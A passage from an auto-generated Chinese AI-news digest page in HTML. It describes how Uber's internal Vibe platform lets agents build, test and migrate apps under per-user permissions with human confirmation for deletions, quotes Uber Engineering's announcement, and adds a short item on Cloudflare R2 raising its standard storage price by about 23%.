Agent 会选乱，现在 Agent 已经能自己判断该用哪一个。Skills 也变短了，更多是把 Agent 指向已有的上下文和例子。<br><br>发布之前，Agent 先把新版本放到预发布位置，再用无头浏览器做端到端检查，看页面有没有加载、按钮能不能用，并报告发现的问题。使用者会维护一份 spec. md，写清应用做什么、需要检查什么。每个应用有 11 个预发布位置，方便多人分别试用改动。需要协作时，可以把应用同步到 git。如果应用需要更严格的控制，负责人可以把它升级，之后生产环境只接受从 git 主分支构建的发布。<br><br>早期应用会在打开页面时现场查询数据，查询容易超时。团队先加上缓存，后来又改成用 Apache Airflow 定时提前刷新。用户提出定时刷新后，Agent 负责写 SQL、安排流水线，并把结果存到应用能读取的地方。<br><br># 权限跟着使用者走<br><br>Vibe 应用本身不保存访问公司数据的凭证。应用或 Agent 调用内部服务时，请求经过 MCP Gateway，并带上当前使用者的身份，再由服务按这个人原有的权限决定能看到什么。没有带上经过验证的使用者身份时，调用会被拒绝。两个人打开同一个应用，各自只能看到自己有权看的内容。支持机器人也只拥有提问者的权限，并且不能执行管理操作。<br><br>应用一开始都是私有的。删除或转移应用时，Agent 只能提出请求。平台随后发一条带确认和取消按钮的私信，本人在 30 分钟内确认后，操作才会执行。<br><br># 平台自己也由 Agent 维护<br><br>Vibe 自身的改动，由 Agent 分拣、实现、评审和验证。支持频道里有一个 Agent，回答怎么做应用、平台出了什么问题，以及用户提出的功能请求。另一个 Agent 会定期回看这些回答，检查问题是否解决、工具调用是否失败，再用评测改进原来的支持 Agent。<br><br>平台掌握从存储到发布的整条链路，所以大的迁移可以交给 Agent 来做。一次文件结构调整中，Agent 在不到一周内迁移了 1.5 万多个应用，其中一天就迁了 15000 个。另一次数据库迁移用了两周，搬走超过 2500 万行、100 GB 数据，部分应用的速度大约提升到原来的 6 倍。</section>
+  <section style="margin:18px 0 0;"><p style="margin:0px 0 0;line-height:0;"><img src="../assets/img/4755a8a95568802e2603.jpg" style="display:block;width:100%;height:auto;margin:0 auto;" referrerpolicy="no-referrer"></p></section>
+  <section style="margin:18px 0 0;padding:14px 15px;background-color:#f7f7f7;border-left:3px solid #b7bec6;">
+  <p style="margin:0 0 8px;font-size:12px;line-height:1.5;color:#999999;">引用内容</p>
+  <p style="margin:0;font-size:14px;line-height:1.6;font-weight:600;color:#444444;">Uber Engineering <span style="font-size:12px;color:#999999;font-weight:400;">@UberEng</span></p>
+  <section style="margin:9px 0 0;font-size:15px;line-height:1.8;color:#555555;word-break:break-word;"><section style="margin:0 0 16px;padding:12px 14px;background-color:#f6f8fa;border-left:3px solid #4f7d9f;">
+  <p style="margin:0 0 6px;font-size:12px;line-height:1.5;font-weight:600;color:#4f7d9f;">中文译文</p>
+  <p style="margin:0;font-size:16px;line-height:1.8;color:#333333;word-break:break-word;">Uber 构建了 Vibe 作为内部前置部署工程师，帮助员工用 AI 进行构建。应对企业 AI 的挑战：访问控制、数据、所有权和验证，同时可与任何兼容的 agent 协作。<br><br>已构建 30k+ 应用。25k+ 用户。<a href="https://x.com/i/article/2124992576860442624" target="_blank" style="color:#1769aa;text-decoration:underline;text-decoration-color:#a9c9df;text-underline-offset:3px;word-break:break-all;overflow-wrap:anywhere;">https://x.com/i/article/2124992576860442624</a></p>
+  </section>
+  <section style="margin:0;">
+  <p style="margin:0 0 6px;font-size:12px;line-height:1.5;color:#999999;">原文</p>
+  <p style="margin:0;font-size:14px;line-height:1.75;color:#666666;word-break:break-word;">Uber built Vibe as an internal forward-deployed engineer to help employees build with AI. Tackling enterprise AI’s challenges: access control, data, ownership, and verification, all while working with any compatible agent.<br><br>30k+ apps built. 25k+ users. <a href="https://x.com/i/article/2124992576860442624" target="_blank" style="color:#1769aa;text-decoration:underline;text-decoration-color:#a9c9df;text-underline-offset:3px;word-break:break-all;overflow-wrap:anywhere;">https://x.com/i/article/2124992576860442624</a></p>
+  </section></section>
+  
+</section>
+</section>
+<section style="margin:0 0 32px;padding:0;">
+  <section style="margin:0 0 14px;padding:0 0 10px;border-bottom:1px solid #e8e8e8;">
+    <p style="margin:0;font-size:17px;line-height:1.6;font-weight:600;color:#333333;"><span style="color:#4f7d9f;">11</span><span style="color:#b5bbc2;font-weight:400;">｜</span>Cloudflare R2 标准存储涨价 23%</p>
+    <p style="margin:5px 0 0;font-size:12px;line-height:1.6;color:#999999;">来源（X） · @vikingmute · 2026-12-11 10:54</p>
+  </section>
+  <section style="margin:0;font-size:16px;line-height:1.85;color:#333333;word-break:break-word;">发现 CF 的 R2 涨价了 <a href="https://developers.cloudflare.com/r2/pricing/" target="_blank" style="color:#1769aa;text-decoration:underline;text-decoration-color:#a9c9df;text-underline-offset:3px;word-break:break-all;overflow-wrap:anywhere;">https://developers.cloudflare.com/r2/pricing/</a><br>R2 Standard 存储从每 GB 每月 $0.015 涨到 $0.0185，涨幅约 23%，其他价格不变，出口流量全免费，理由是全球硬件成本提高，价格仍然比 S3 低。<br><br>对于没用多少存储的应用，这个涨价应该是感知不到的。</section>
+  
+  
+</section>
+</section></article>
+<a class="back" href="../index.html#archive">← 返回首页 / 往期列表</a></div>
+<footer>AI小道消息 · 自动生成发布</footer>
+</body>
+</html>
